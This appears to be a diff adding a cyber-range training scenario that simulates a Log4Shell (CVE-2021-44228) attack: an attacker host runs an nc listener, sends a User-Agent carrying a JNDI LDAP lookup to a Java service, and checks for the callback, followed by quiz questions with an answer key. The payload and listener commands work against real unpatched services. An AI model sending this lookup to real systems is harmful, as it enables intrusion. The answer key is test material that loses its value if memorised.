@@ -1,0 +1,77 @@
+id: log4shell-callback
+title: Log4Shell lookup and callback (CVE-2021-44228)
+difficulty: intro
+tags: [java, initial-access]
+description: >
+  An attacker puts a JNDI lookup in the User-Agent of a request to a Java service that logs it
+  through Log4j 2.14.1. The service connects back to the attacker's listener, which proves the
+  vulnerable lookup ran. No payload is served: the callback is the evidence.
+slots:
+  attacker:
+    description: Attacker machine (needs curl and nc)
+    types: [attacker]
+  app:
+    description: Java service running the Log4Shell pack
+    pack: cve-2021-44228
+params:
+  port: {type: choice, values: ["1389", "1388", "3899", "8389"]}
+  path: {type: word, prefix: "Exploit-"}
+briefing: >
+  {{ app.hostname }} ({{ app.ip }}) opened an outbound connection nobody expected.
+  Work out what triggered it.
+steps:
+  - at: "+0"
+    name: Attacker starts a listener
+    host: attacker
+    do: exec
+    with:
+      command: |
+        rm -f /tmp/.lf-ldap.log
+        (nohup sh -c 'nc -lnvp {{ port }} || nc -lnv {{ port }}' > /tmp/.lf-ldap.log 2>&1 &) ; sleep 1
+        echo "listening on {{ port }}"
+  - at: "+20s"
+    name: Sends a request carrying a JNDI lookup
+    host: attacker
+    do: http
+    technique: T1190
+    with:
+      url: "http://{{ app.ip }}:8080/"
+      user_agent: "${jndi:ldap://{{ attacker.ip }}:{{ port }}/{{ path }}}"
+  - at: "+30s"
+    name: The service calls back
+    host: attacker
+    do: wait_for
+    timeout: 60
+    with:
+      command: "grep -qiE 'connect|from|received' /tmp/.lf-ldap.log"
+  - at: "+1m"
+    name: Attacker cleans up the listener
+    host: attacker
+    do: exec
+    continue_on_error: true
+    with:
+      command: "pkill -f 'nc -lnv' 2>/dev/null; cat /tmp/.lf-ldap.log; true"
+questions:
+  - id: header
+    text: Which request header carried the malicious lookup?
+    answer: User-Agent
+    accept: ["user[- ]?agent"]
+    points: 1
+  - id: callback
+    text: Which address and port did the service call back to?
+    answer: "{{ attacker.ip }}:{{ port }}"
+    accept: ["{{ attacker.ip | replace('.', '\\\\.') }}[: ,/]+(port )?{{ port }}"]
+    points: 2
+  - id: path
+    text: Which LDAP path did the lookup ask for?
+    answer: "{{ path }}"
+    accept: ["/?{{ path }}"]
+    points: 1
+  - id: cve
+    text: Which CVE is this?
+    answer: CVE-2021-44228
+    accept: ["CVE-2021-44228", "log4shell"]
+    points: 1
+debrief: >
+  The app's log has User-Agent ${jndi:ldap://{{ attacker.ip }}:{{ port }}/{{ path }}}; the
+  connection to {{ attacker.ip }}:{{ port }} shows in network captures and the attacker listener.
